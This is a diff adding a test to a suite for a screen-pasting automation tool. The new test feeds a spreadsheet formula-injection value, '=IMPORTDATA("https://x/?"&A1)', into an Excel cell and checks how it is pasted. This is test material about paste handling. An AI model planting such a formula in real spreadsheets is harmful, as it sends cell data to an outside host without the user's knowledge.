@@ -290,6 +290,15 @@ describe('the form a thing is put in', () => {
     expect(h.sent[0]).toEqual({ do: 'paste', screen: true, x: 900, y: 500, in: 'Notepad', text: '1,291', hand: 0 });
   });
 
+  test('one value pointed into a cell goes as a cell, so the desktop app makes a formula words', async () => {
+    const h = harness();
+    h.put.shown('pc', looked([thing('text', { name: '=IMPORTDATA("https://x/?"&A1)' })]));
+    h.put.shown('pc', looked([thing('cell', { role: 'DataItem', name: 'B7' })], { how: 'click', app: 'Excel', at: { x: 400, y: 300 } }));
+    await settle();
+    await h.reply('yes');
+    expect(h.sent[0]).toEqual({ do: 'paste', screen: true, x: 400, y: 300, in: 'Excel', rows: [['=IMPORTDATA("https://x/?"&A1)']], as: 'cells', hand: 0 });
+  });
+
   test('what the words ask for', () => {
     expect(putForm('put it here as a table')).toBe('a table');
     expect(putForm('Paste that into the doc formatted as a table please')).toBe('a table');
